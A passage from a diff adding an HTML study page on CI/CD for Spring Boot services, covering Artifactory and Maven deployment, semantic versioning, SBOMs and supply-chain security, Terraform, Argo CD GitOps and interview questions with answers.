+  &lt;/mirrors&gt;
+&lt;/settings&gt;</code></pre>
+<pre><code class="language-xml">&lt;!-- pom.xml: where mvn deploy uploads --&gt;
+&lt;distributionManagement&gt;
+  &lt;repository&gt;
+    &lt;id&gt;artifactory&lt;/id&gt;
+    &lt;url&gt;https://acme.jfrog.io/artifactory/libs-release-local&lt;/url&gt;
+  &lt;/repository&gt;
+  &lt;snapshotRepository&gt;
+    &lt;id&gt;artifactory&lt;/id&gt;
+    &lt;url&gt;https://acme.jfrog.io/artifactory/libs-snapshot-local&lt;/url&gt;
+  &lt;/snapshotRepository&gt;
+&lt;/distributionManagement&gt;</code></pre>
+<p>Maven picks <code>snapshotRepository</code> when the version ends in <code>-SNAPSHOT</code>, otherwise <code>repository</code>. The <code>&lt;id&gt;</code> links to the credentials in <code>settings.xml</code>. In GitHub Actions, <code>actions/setup-java</code> can generate this file with <code>server-id</code>, <code>server-username</code>, <code>server-password</code> inputs (env var names, filled from secrets). JFrog also offers the <code>jf</code> CLI and the <code>jfrog/setup-jfrog-cli</code> action, which supports OIDC so you need no stored token.</p>
+
+<h3>Docker images in Artifactory</h3>
+<pre><code class="language-bash">docker login acme.jfrog.io                                   # user + access token
+docker tag orders:1.4.0 acme.jfrog.io/docker-local/orders:1.4.0
+docker push acme.jfrog.io/docker-local/orders:1.4.0
+docker pull acme.jfrog.io/docker-virtual/eclipse-temurin:25-jre   # Docker Hub through the remote cache</code></pre>
+<p>Pulling base images through a remote repository avoids Docker Hub rate limits and keeps a copy if an upstream tag disappears. The exact URL form (repository path vs subdomain) depends on how the admin configured the Docker access method.</p>
+
+<h3>The other options</h3>
+<table>
+<tr><th>Product</th><th>Formats</th><th>Notes</th></tr>
+<tr><td><b>JFrog Artifactory</b></td><td>Universal (Maven, Gradle, Docker/OCI, npm, PyPI, Helm, Go…)</td><td>Local/remote/virtual, Xray scanning, release bundles and promotion. SaaS or self-hosted.</td></tr>
+<tr><td><b>Sonatype Nexus Repository</b></td><td>Maven, Docker, npm, PyPI, raw…</td><td>Hosted/proxy/group. Popular self-hosted option. (Sonatype also runs Maven Central's publishing portal.)</td></tr>
+<tr><td><b>GitHub Packages</b></td><td>Maven (<code>https://maven.pkg.github.com/OWNER/REPO</code>), npm, NuGet, RubyGems, containers (<code>ghcr.io</code>)</td><td>Auth with <code>GITHUB_TOKEN</code> in Actions (<code>packages: write</code>). Maven consumers need a token even for public packages. No proxying of Maven Central.</td></tr>
+<tr><td><b>GCP Artifact Registry</b></td><td>Docker/OCI, Maven, npm, Python, Go, Apt/Yum</td><td>Standard, <b>remote</b> (proxy) and <b>virtual</b> repositories, like Artifactory. IAM-based access, vulnerability scanning. Docker: <code>REGION-docker.pkg.dev/PROJECT/REPO/IMAGE</code>; Maven through the <code>artifactregistry-maven-wagon</code> extension or an access token. Replaces Container Registry (gcr.io).</td></tr>
+</table>
+
+<h2 id="versioning">Semantic versioning, SNAPSHOT and release <span class="lvl l3">Deep dive</span></h2>
+<p>A version number is a promise to the people who depend on you. SemVer (Semantic Versioning) encodes that promise in three numbers.</p>
+<figure>
+<svg viewBox="0 0 760 140" role="img" aria-label="Semantic version 2.7.1 broken into major, minor and patch">
+  <text x="380" y="50" text-anchor="middle" font-size="40" font-weight="700">2 . 7 . 1 -rc.1 +build.42</text>
+  <path class="line" d="M233,62 L150,95" marker-end="url(#ah)"/><text x="120" y="115" text-anchor="middle" font-size="13">MAJOR: breaking change</text>
+  <path class="line" d="M285,62 L285,95" marker-end="url(#ah)"/><text x="300" y="115" text-anchor="middle" font-size="13">MINOR: new, compatible</text>
+  <path class="line" d="M338,62 L440,95" marker-end="url(#ah)"/><text x="470" y="115" text-anchor="middle" font-size="13">PATCH: bug fix</text>
+  <path class="line" d="M420,62 L590,95" marker-end="url(#ah)"/><text x="620" y="115" text-anchor="middle" font-size="13">pre-release (lower than 2.7.1)</text>
+  <text x="620" y="133" text-anchor="middle" font-size="12" class="muted">+metadata: ignored for ordering</text>
+</svg>
+</figure>
+<ul>
+<li><b>MAJOR</b> when you break the public API, <b>MINOR</b> for backwards-compatible features, <b>PATCH</b> for backwards-compatible fixes. <code>0.y.z</code> means "anything may change".</li>
+<li>For a deployed service (not a library), the "API" is its HTTP/event contract. Many teams version services by date or commit instead; what matters is that every deployed artifact has a unique, immutable version traceable to a commit.</li>
+<li><b>Maven SNAPSHOT</b> (<code>1.5.0-SNAPSHOT</code>) is "work towards 1.5.0", mutable, re-deployable, stored with timestamps. <b>Release</b> (<code>1.5.0</code>) is immutable; release repositories reject redeploys. Never deploy a SNAPSHOT to production, and never let a release depend on a SNAPSHOT (the Maven Release and Enforcer plugins check this). Details in <a href="q-tools.html#q83">q-tools Q83</a>.</li>
+<li>Automating versions: derive from Git tags (<code>git describe</code>, the JGitVer or axion-release plugins), or use Maven CI-friendly versions <code>&lt;version&gt;${revision}&lt;/version&gt;</code> with <code>mvn -Drevision=1.5.0 deploy</code>. Conventional Commits (<code>feat:</code>, <code>fix:</code>, <code>feat!:</code>) plus tools like release-please can bump SemVer and write changelogs automatically.</li>
+<li>Docker tags: push <code>1.5.0</code>, maybe <code>1.5</code> and <code>1</code> as moving aliases, plus the commit SHA. Deploy by digest.</li>
+</ul>
+
+<h2 id="supply">SBOMs and supply-chain security <span class="lvl l3">Deep dive</span></h2>
+<p>You do not only ship your code: a Spring Boot jar contains a hundred or more third-party libraries, the image adds an OS, and the pipeline itself runs third-party actions. Supply-chain security answers "what exactly is in this artifact, and can I prove where it came from?"</p>
+<pre class="mermaid">flowchart LR
+  SRC["Source (reviewed, signed commits)"] --> BLD["Build on hosted runner"]
+  DEP["Dependencies (Dependabot, scanning)"] --> BLD
+  BLD --> ART["Artifact + digest"]
+  BLD --> SBOM["SBOM: what is inside"]
+  BLD --> PROV["Provenance: how, where, from which commit"]
+  ART --> SIGN["Signature (Sigstore cosign)"]
+  SIGN --> DEPLOY["Deploy only if verified (policy)"]
+  SBOM --> DEPLOY
+  PROV --> DEPLOY
+</pre>
+<h3>SBOM (Software Bill Of Materials)</h3>
+<ul>
+<li>A machine-readable ingredient list: every component, version, licence, hash. Formats: <b>CycloneDX</b> (OWASP) and <b>SPDX</b> (Linux Foundation).</li>
+<li>Generate for Maven with <code>org.cyclonedx:cyclonedx-maven-plugin</code>; Spring Boot (3.3+) picks it up automatically and exposes it at <code>/actuator/sbom</code>. For images: <code>docker buildx build --sbom=true</code>, <code>syft</code>, <code>trivy image --format cyclonedx</code>.</li>
+<li>When the next Log4Shell-style CVE appears, you query SBOMs to find affected services in minutes instead of grepping every repo.</li>
+</ul>
+<h3>SLSA and provenance</h3>
+<ul>
+<li><b>SLSA</b> (Supply-chain Levels for Software Artifacts, pronounced "salsa") is a framework of increasing guarantees. In SLSA v1.0, the Build track has levels: <b>L1</b> provenance exists, <b>L2</b> signed provenance from a hosted build platform, <b>L3</b> hardened build platform where builds cannot influence each other or forge provenance.</li>
+<li><b>Provenance</b> is a signed statement: "artifact with digest X was built from repo Y at commit Z by workflow W". GitHub Actions can produce it with <code>actions/attest-build-provenance</code> (needs <code>id-token: write</code> and <code>attestations: write</code>), verified with <code>gh attestation verify</code>. <code>docker/build-push-action</code> attaches BuildKit provenance with <code>provenance: mode=max</code>.</li>
+<li><b>Signing</b>: Sigstore <b>cosign</b> signs images keylessly with the workflow's OIDC identity. Admission policies (Binary Authorization on GCP, Kyverno on Kubernetes) can refuse unsigned images.</li>
+</ul>
+<h3>Dependabot</h3>
+<pre><code class="language-yaml"># .github/dependabot.yml
+version: 2
+updates:
+  - package-ecosystem: maven
+    directory: /
+    schedule: { interval: weekly }
+    groups:
+      spring:
+        patterns: ["org.springframework*"]
+  - package-ecosystem: docker          # bumps FROM eclipse-temurin:... in the Dockerfile
+    directory: /
+    schedule: { interval: weekly }
+  - package-ecosystem: github-actions  # bumps action versions and pinned SHAs
+    directory: /
+    schedule: { interval: weekly }</code></pre>
+<p>Dependabot <b>alerts</b> tell you about vulnerable dependencies (from the GitHub Advisory Database), <b>security updates</b> open PRs to fix them, and <b>version updates</b> (the file above) keep everything current. Renovate is a popular, more configurable alternative. Your CI must be trustworthy enough to merge these PRs with confidence.</p>
+
+<h2 id="iac">Infrastructure as code: Terraform basics <span class="lvl l3">Deep dive</span></h2>
+<p>IaC (Infrastructure as Code) means describing servers, databases and networks in versioned text files instead of clicking in a console: reviewable, repeatable, and the console stops being the only record of what exists. Terraform (by HashiCorp; OpenTofu is its open-source fork) is the most common tool.</p>
+<pre><code class="language-bash"># main.tf (HCL: HashiCorp Configuration Language)
+terraform {
+  required_providers {
+    google = { source = "hashicorp/google", version = "~&gt; 6.0" }
+  }
+  backend "gcs" {                       # remote state in a bucket, with locking
+    bucket = "acme-tf-state"
+    prefix = "orders/prod"
+  }
+}
+
+provider "google" {
+  project = var.project_id
+  region  = "europe-west1"
+}
+
+resource "google_artifact_registry_repository" "apps" {
+  repository_id = "apps"
+  format        = "DOCKER"
+  location      = "europe-west1"
+}
+
+resource "google_cloud_run_v2_service" "orders" {
+  name     = "orders"
+  location = "europe-west1"
+  template {
+    service_account = google_service_account.orders.email
+    containers {
+      image = var.image                 # set by the pipeline, e.g. ...orders@sha256:...
+      resources { limits = { memory = "1Gi", cpu = "2" } }
+    }
+  }
+}</code></pre>
+<pre class="mermaid">flowchart LR
+  CODE["*.tf in Git"] --> PLAN["terraform plan (in PR: shows the diff)"]
+  STATE[("State file in GCS bucket")] --> PLAN
+  PLAN --> REVIEW{"Reviewed"}
+  REVIEW --> APPLY["terraform apply (after merge)"]
+  APPLY --> CLOUD["GCP resources"]
+  APPLY --> STATE
+</pre>
+<ul>
+<li><b>Provider</b>: plugin for an API (google, aws, kubernetes, github). <b>Resource</b>: a thing to manage. <b>Data source</b>: read something that exists. <b>Module</b>: reusable group of resources. <b>Variables/outputs</b>: inputs and results.</li>
+<li><b>State</b>: Terraform's record mapping resources to real IDs. Keep it remote with locking (GCS, S3 + DynamoDB/lockfile, Terraform Cloud). It can contain secrets: restrict access.</li>
+<li>Workflow: <code>terraform fmt</code>, <code>init</code>, <code>validate</code>, <code>plan</code> (dry run), <code>apply</code>. In CI, post the plan on the PR and apply after merge, authenticating with OIDC like above.</li>
+<li>Drift: someone changed it in the console. <code>plan</code> shows it; the fix is to change the code, not the console.</li>
+<li>Common split: Terraform owns long-lived infra (networks, databases, registries, IAM, the Cloud Run service); the app pipeline only updates the image.</li>
+</ul>
+
+<h2 id="gitops">GitOps with Argo CD (briefly) <span class="lvl l3">Deep dive</span></h2>
+<p>GitOps turns deployment around: instead of the pipeline pushing into the cluster, an agent inside the cluster keeps pulling the desired state from Git and makes the cluster match it, like a thermostat constantly correcting the room to the set temperature.</p>
+<pre class="mermaid">flowchart LR
+  APPREPO["App repo"] -->|"CI builds image"| REG[("Registry")]
+  APPREPO -->|"CI opens PR: bump image tag"| CFG["Config repo (Helm / Kustomize manifests)"]
+  CFG -->|"watch"| ARGO["Argo CD in cluster"]
+  ARGO -->|"sync: kubectl apply"| K8S["Kubernetes cluster"]
+  K8S -->|"live state"| ARGO
+  ARGO -->|"pull"| REG
+</pre>
+<ul>
+<li><b>Git is the source of truth</b>: every change to production is a commit (audit log, review, revert = rollback).</li>
+<li><b>Pull-based</b>: CI never needs cluster credentials; Argo CD (or Flux) runs inside the cluster.</li>
+<li><b>Drift detection and self-healing</b>: manual <code>kubectl edit</code> changes show as "OutOfSync" and can be reverted automatically.</li>
+<li>Argo CD <code>Application</code> resources point at a repo, path and target namespace; Argo Rollouts adds canary/blue-green for Kubernetes. Kubernetes concepts are on <a href="arch-kubernetes.html">the Kubernetes page</a>.</li>
+<li>GitOps fits Kubernetes best. For Cloud Run, the pipeline-driven deploy above (or Terraform) is the usual approach.</li>
+</ul>
+
+<h2 id="qa">Interview questions <span class="lvl l3">Deep dive</span></h2>
+<details class="qa"><summary><span class="qn">Q1</span>Continuous delivery vs continuous deployment?</summary><div class="ans">Both mean every change goes through an automated pipeline and ends up releasable. Delivery stops before production and a human decides when to deploy; deployment ships every green change to production automatically. Continuous integration (frequent merges, automated build and test) is the prerequisite for both.</div></details>
+<details class="qa"><summary><span class="qn">Q2</span>Describe the pipeline you would build for a Spring Boot microservice.</summary><div class="ans">PR: compile, unit and integration tests (Testcontainers), SonarQube gate, dependency scan. Main: build an image once (multi-stage or Jib), scan it, push to the registry with SBOM and provenance, deploy to staging by digest, smoke test, then promote the same digest to production via an approved environment, using canary or blue/green with automatic rollback on failed health checks.</div></details>
+<details class="qa"><summary><span class="qn">Q3</span>Jobs vs steps in GitHub Actions? How do jobs share data?</summary><div class="ans">A job runs on its own fresh runner; steps inside a job run sequentially and share the filesystem. Jobs run in parallel unless ordered by <code>needs</code>. They share data through job outputs (small strings like a digest), artifacts (files) or caches, or through an external store like a registry.</div></details>
+<details class="qa"><summary><span class="qn">Q4</span>How does a GitHub workflow authenticate to GCP without a service account key?</summary><div class="ans">Workload Identity Federation: the job (with <code>id-token: write</code>) gets an OIDC JWT from GitHub, Google STS verifies it against a workload identity pool provider whose attribute condition restricts the repo/branch, and returns a short-lived token, optionally impersonating a service account. <code>google-github-actions/auth</code> does the exchange. Nothing long-lived is stored.</div></details>
+<details class="qa"><summary><span class="qn">Q5</span>How do you harden GitHub Actions?</summary><div class="ans">Minimal <code>permissions</code> (read-only default), pin third-party actions by commit SHA and let Dependabot update them, OIDC instead of stored cloud secrets, environment protection rules for production, avoid script injection by passing event data through env vars, never build fork code under <code>pull_request_target</code>, CODEOWNERS on workflow files, ephemeral self-hosted runners.</div></details>
+<details class="qa"><summary><span class="qn">Q6</span>Reusable workflow vs composite action?</summary><div class="ans">A reusable workflow (<code>on: workflow_call</code>) is called at job level and can contain multiple jobs, runners, environments and secrets: good for standard pipelines across many repos. A composite action bundles steps and is used as one step inside your job: good for shared setup like "JDK + settings.xml".</div></details>
+<details class="qa"><summary><span class="qn">Q7</span>Blue/green vs canary vs rolling?</summary><div class="ans">Rolling replaces instances gradually; cheap, but both versions serve traffic during the rollout. Blue/green starts a full parallel environment and switches all traffic at once; instant rollback, double capacity. Canary sends a small percentage to the new version and increases while metrics stay healthy; limits blast radius but needs good observability and traffic splitting. All need backwards-compatible APIs and DB migrations (expand and contract).</div></details>
+<details class="qa"><summary><span class="qn">Q8</span>Explain Artifactory local, remote and virtual repositories.</summary><div class="ans">Local stores artifacts you publish (releases, snapshots, images). Remote is a caching proxy for an external repo like Maven Central or Docker Hub. Virtual aggregates locals and remotes behind one URL with a resolution order and default deploy target, so developers configure a single mirror in <code>settings.xml</code>. Nexus equivalents: hosted, proxy, group.</div></details>
+<details class="qa"><summary><span class="qn">Q9</span>Why "build once, deploy many"? Why deploy by digest?</summary><div class="ans">Rebuilding per environment can produce a different artifact (new dependency versions, base image updates), so what you tested is not what you ship. Build once with an immutable version and promote it. Image tags are mutable; the digest (sha256 of the manifest) guarantees byte-for-byte the same image.</div></details>
+<details class="qa"><summary><span class="qn">Q10</span>What are SBOM, provenance and SLSA?</summary><div class="ans">An SBOM lists every component in an artifact (CycloneDX or SPDX), so you can find affected services when a CVE appears. Provenance is signed metadata proving which source, commit and build produced an artifact. SLSA is a framework of levels for build integrity (L1 provenance exists, L2 signed by a hosted platform, L3 hardened, isolated builds).</div></details>
+<details class="qa"><summary><span class="qn">Q11</span>What is Terraform state and why keep it remote?</summary><div class="ans">State maps your configuration to real resource IDs and stores their attributes; Terraform uses it to compute plans. Remote state (GCS, S3, Terraform Cloud) with locking lets a team and CI share it without two applies corrupting it. It may contain secrets, so restrict access and enable versioning on the bucket.</div></details>
+<details class="qa"><summary><span class="qn">Q12</span>What is GitOps, and how is it different from a push-based pipeline?</summary><div class="ans">In GitOps the desired state lives in Git and an in-cluster agent (Argo CD, Flux) pulls and reconciles continuously, detecting and correcting drift. A push-based pipeline runs <code>kubectl</code>/<code>helm</code> from CI with cluster credentials and only acts when the pipeline runs. GitOps gives audit trail, easy rollback (git revert) and no cluster credentials in CI.</div></details>
+
+<h2 id="sources">Sources and further reading</h2>
+<ul class="sources">
+<li><a href="https://docs.github.com/en/actions/get-started/understand-github-actions">GitHub Docs: Understanding GitHub Actions</a></li>
+<li><a href="https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax">GitHub Docs: Workflow syntax</a></li>
+<li><a href="https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/use-jobs/run-variations-of-jobs-in-a-workflow">GitHub Docs: Matrix strategies</a> and <a href="https://docs.github.com/en/actions/reference/workflows-and-actions/dependency-caching">Dependency caching</a></li>
+<li><a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments">GitHub Docs: Managing environments for deployment</a></li>
+<li><a href="https://docs.github.com/en/actions/concepts/security/openid-connect">GitHub Docs: OpenID Connect</a> and <a href="https://docs.github.com/en/actions/reference/security/secure-use">Secure use reference</a></li>
+<li><a href="https://docs.github.com/en/actions/how-tos/reuse-automations/reuse-workflows">GitHub Docs: Reusing workflows</a> and <a href="https://docs.github.com/en/actions/tutorials/create-actions/create-a-composite-action">Creating a composite action</a></li>
+<li><a href="https://docs.github.com/en/code-security/dependabot">GitHub Docs: Dependabot</a> and <a href="https://docs.github.com/en/actions/how-tos/secure-your-work/use-artifact-attestations">Artifact attestations</a></li>
+<li><a href="https://github.com/google-github-actions/auth">google-github-actions/auth</a> and <a href="https://github.com/google-github-actions/deploy-cloudrun">deploy-cloudrun</a></li>
+<li><a href="https://cloud.google.com/iam/docs/workload-identity-federation-with-deployment-pipelines">Google Cloud: Workload Identity Federation with deployment pipelines</a></li>
+<li><a href="https://cloud.google.com/artifact-registry/docs">Google Cloud: Artifact Registry documentation</a> and <a href="https://cloud.google.com/run/docs/rollouts-rollbacks-traffic-migration">Cloud Run rollouts, rollbacks and traffic migration</a></li>
+<li><a href="https://jfrog.com/help/r/jfrog-artifactory-documentation/repository-management">JFrog docs: Artifactory repository management (local, remote, virtual)</a> and <a href="https://jfrog.com/help/r/jfrog-artifactory-documentation/maven-repositories">Maven repositories</a></li>
+<li><a href="https://help.sonatype.com/en/repository-types.html">Sonatype Nexus: Repository types</a></li>
+<li><a href="https://docs.github.com/en/packages/working-with-a-github-packages-registry/working-with-the-apache-maven-registry">GitHub Docs: Working with the Apache Maven registry</a></li>
+<li><a href="https://semver.org/">Semantic Versioning 2.0.0</a>, <a href="https://slsa.dev/spec/v1.0/levels">SLSA v1.0 levels</a>, <a href="https://cyclonedx.org/">CycloneDX</a></li>
+<li><a href="https://docs.spring.io/spring-boot/reference/actuator/endpoints.html">Spring Boot reference: Actuator endpoints (sbom)</a></li>
+<li><a href="https://developer.hashicorp.com/terraform/intro">Terraform: Introduction</a>, <a href="https://argo-cd.readthedocs.io/en/stable/">Argo CD documentation</a></li>
+<li><a href="https://martinfowler.com/articles/continuousIntegration.html">Martin Fowler: Continuous Integration</a>, <a href="https://martinfowler.com/bliki/BlueGreenDeployment.html">BlueGreenDeployment</a>, <a href="https://martinfowler.com/bliki/CanaryRelease.html">CanaryRelease</a></li>
+<li><a href="https://trunkbaseddevelopment.com/">trunkbaseddevelopment.com</a>, <a href="https://dora.dev/">DORA research</a></li>
+<li><a href="https://www.baeldung.com/ops/github-actions-java">Baeldung: GitHub Actions for Java projects</a></li>
+</ul>
+</main>
+</body>
+</html>
